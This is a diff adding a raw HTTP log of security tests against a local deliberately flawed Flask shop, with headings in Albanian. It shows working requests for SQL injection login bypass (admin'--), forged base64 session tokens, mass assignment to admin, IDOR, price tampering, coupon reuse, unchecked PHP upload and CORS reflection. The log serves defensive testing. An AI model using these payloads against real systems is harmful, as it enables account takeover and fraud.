@@ -1,0 +1,572 @@
+FIEK Shop – Raw HTTP PARA rregullimit (app.py)
+Gjeneruar: 2026-12-19 22:34:59  |  Target: http://127.0.0.1:5000
+Tokenat e sesionit dhe CSRF janë maskuar (4 karakteret e para + ****).
+
+==============================================================================
+[T1] IDOR – alice kërkon porosinë 1002 të bob-it
+==============================================================================
+--- KËRKESA ---
+GET /api/orders/1002 HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=Mjp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: application/json
+Content-Length: 103
+Connection: close
+
+{
+  "id": 1002,
+  "item": "Phone",
+  "owner": "bob",
+  "price": 500.0,
+  "qty": 2,
+  "total": 1000.0
+}
+
+
+==============================================================================
+[T1b] Referenca për Comparer – bob kërkon porosinë e vet 1002
+==============================================================================
+--- KËRKESA ---
+GET /api/orders/1002 HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=Mzp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: application/json
+Content-Length: 103
+Connection: close
+
+{
+  "id": 1002,
+  "item": "Phone",
+  "owner": "bob",
+  "price": 500.0,
+  "qty": 2,
+  "total": 1000.0
+}
+
+
+==============================================================================
+[T2] Funksion admin si user (alice)
+==============================================================================
+--- KËRKESA ---
+GET /admin/users HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=Mjp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 648
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><h3>Admin: all users</h3><table border=1><tr><th>id<th>user<th>role<th>email</tr><tr><td>1<td>admin<td>admin<td>admin@fiek-shop.local</tr><tr><td>2<td>alice<td>user<td>alice@fiek-shop.local</tr><tr><td>3<td>bob<td>user<td>bob@fiek-shop.local</tr></table></body>
+
+==============================================================================
+[T3] Atributet e cookie-t te Set-Cookie pas login-it
+==============================================================================
+--- KËRKESA ---
+POST /login HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 32
+Connection: close
+
+username=alice&password=alice123
+--- PËRGJIGJA ---
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 203
+Location: /profile
+Set-Cookie: session=Mjp1****; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/profile">/profile</a>. If not, click the link.
+
+
+==============================================================================
+[T4] Token i falsifikuar 2:admin (MjphZG1pbg)
+==============================================================================
+--- KËRKESA ---
+GET /admin/users HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=MjphZG1pbg
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 649
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / admin)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><h3>Admin: all users</h3><table border=1><tr><th>id<th>user<th>role<th>email</tr><tr><td>1<td>admin<td>admin<td>admin@fiek-shop.local</tr><tr><td>2<td>alice<td>user<td>alice@fiek-shop.local</tr><tr><td>3<td>bob<td>user<td>bob@fiek-shop.local</tr></table></body>
+
+==============================================================================
+[T5] Cookie e vjetër e bob-it pas logout
+==============================================================================
+--- KËRKESA ---
+GET /profile HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=Mzp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 599
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(bob / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr>
+    <h3>Your profile</h3>
+    <p>id=3 username=bob role=user email=bob@fiek-shop.local</p>
+    <h4>Your orders</h4>
+    <p><a href="/orders/1002">Order 1002</a> (<a href="/api/orders/1002">API</a>)</p>
+    </body>
+
+==============================================================================
+[T6] Mass assignment – role=admin te /register
+==============================================================================
+--- KËRKESA ---
+POST /register HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+Connection: close
+
+username=mallory&password=Passw0rd%21&role=admin
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 431
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop </h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><p>Registered with role=<b>admin</b></p><a href='/login'>login</a></body>
+
+==============================================================================
+[T7] Sasi negative dhe çmim i ndryshuar te /cart
+==============================================================================
+--- KËRKESA ---
+POST /cart HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=Mjp1****
+Content-Length: 28
+Connection: close
+
+item=Laptop&qty=-5&price=100
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 462
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><p>Order placed: Laptop x-5 = <b>-500.0</b></p><p>Order id: 1003</p></body>
+
+==============================================================================
+[T8a] Kuponi – përdorimi i parë
+==============================================================================
+--- KËRKESA ---
+POST /coupon HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=Mjp1****
+Content-Length: 28
+Connection: close
+
+code=WELCOME10&order_id=1001
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: application/json
+Content-Length: 121
+Connection: close
+
+{
+  "code": "WELCOME10",
+  "new_total": 810.0,
+  "ok": true,
+  "old_total": 900.0,
+  "order_id": 1001,
+  "percent": 10
+}
+
+
+==============================================================================
+[T8b] Kuponi – përdorimi i dytë (e njëjta kërkesë)
+==============================================================================
+--- KËRKESA ---
+POST /coupon HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=Mjp1****
+Content-Length: 28
+Connection: close
+
+code=WELCOME10&order_id=1001
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: application/json
+Content-Length: 121
+Connection: close
+
+{
+  "code": "WELCOME10",
+  "new_total": 729.0,
+  "ok": true,
+  "old_total": 810.0,
+  "order_id": 1001,
+  "percent": 10
+}
+
+
+==============================================================================
+[T9] SQL injection në login (admin'-- )
+==============================================================================
+--- KËRKESA ---
+POST /login HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 29
+Connection: close
+
+username=admin'--+&password=x
+--- PËRGJIGJA ---
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 203
+Location: /profile
+Set-Cookie: session=MTphZG1pbg; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/profile">/profile</a>. If not, click the link.
+
+
+==============================================================================
+[T9b] Thonjëz e vetme – mesazhi i gabimit
+==============================================================================
+--- KËRKESA ---
+POST /login HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 21
+Connection: close
+
+username='&password=x
+--- PËRGJIGJA ---
+HTTP/1.1 500 INTERNAL SERVER ERROR
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 473
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop </h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><pre>DB error: unrecognized token: "x'"
+Query: SELECT * FROM users WHERE username=''' AND password='x'</pre></body>
+
+==============================================================================
+[T10] Reflected input me shënjues të padëmshëm
+==============================================================================
+--- KËRKESA ---
+GET /search?q=test123%3Cb%3E HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=Mjp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 458
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><h3>Search results for: test123<b></h3><p>No products found.</p></body>
+
+==============================================================================
+[T11] Ngarkim skedari .php
+==============================================================================
+--- KËRKESA ---
+POST /upload HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: multipart/form-data; boundary=----BurpBoundary7MA4YWxk
+Cookie: session=Mjp1****
+Content-Length: 185
+Connection: close
+
+------BurpBoundary7MA4YWxk
+Content-Disposition: form-data; name="file"; filename="test.php"
+Content-Type: application/x-php
+
+<?php echo "test123"; ?>
+------BurpBoundary7MA4YWxk--
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 470
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><p>Uploaded: <a href='/uploads/test.php'>test.php</a> (type not checked)</p></body>
+
+==============================================================================
+[T12] Header-at e sigurisë dhe CORS me Origin të huaj
+==============================================================================
+--- KËRKESA ---
+GET / HTTP/1.1
+Host: 127.0.0.1:5000
+Origin: https://evil.example
+Cookie: session=Mjp1****
+Connection: close
+
+
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1030
+Access-Control-Allow-Origin: https://evil.example
+Access-Control-Allow-Credentials: true
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop <small>(alice / user)</small></h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr>
+    <h3>Products</h3>
+    <ul><li>Laptop - 900</li><li>Phone - 500</li><li>Headphones - 80</li></ul>
+    <form action="/cart" method="post">
+      Item: <input name="item" value="Laptop">
+      Qty: <input name="qty" value="1">
+      Price: <input name="price" value="900">
+      <button>Add to cart & order</button>
+    </form>
+    <form action="/coupon" method="post">
+      Order id: <input name="order_id" value="1001">
+      Coupon: <input name="code" value="WELCOME10">
+      <button>Apply coupon</button>
+    </form>
+    <form action="/search" method="get">
+      Search: <input name="q"><button>Search</button>
+    </form>
+    </body>
+
+==============================================================================
+[N1] Stored XSS – username me HTML te /register
+==============================================================================
+--- KËRKESA ---
+POST /register HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+Connection: close
+
+username=%3Cb%3Ex%3C%2Fb%3Etest123&password=Passw0rd%21
+--- PËRGJIGJA ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 430
+Connection: close
+
+
+<!doctype html><title>FIEK Shop</title>
+<body style="font-family:sans-serif;max-width:720px;margin:2em auto">
+<h2>FIEK Shop </h2>
+<p>
+<a href="/">Home</a> |
+<a href="/login">Login</a> |
+<a href="/register">Register</a> |
+<a href="/profile">Profile</a> |
+<a href="/upload">Upload</a> |
+<a href="/admin/users">Admin</a> |
+<a href="/logout">Logout</a>
+</p><hr><p>Registered with role=<b>user</b></p><a href='/login'>login</a></body>
+
+==============================================================================
+[N3] Login i bob-it pas 5 përpjekjeve të gabuara
+==============================================================================
+--- KËRKESA ---
+POST /login HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 28
+Connection: close
+
+username=bob&password=bob123
+--- PËRGJIGJA ---
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:35:00 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 203
+Location: /profile
+Set-Cookie: session=Mzp1****; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/profile">/profile</a>. If not, click the link.
+
+
+==============================================================================
+[N4] Dy kyçje radhazi të alice-s – a ndryshon tokeni?
+==============================================================================
+--- PËRGJIGJA ---
+Token 1: Mjp1c2Vy
+Token 2: Mjp1c2Vy
+I njëjtë: True
+(Tokenat lihen të pamaskuar këtu sepse janë thjesht base64 i '2:user'.)
+
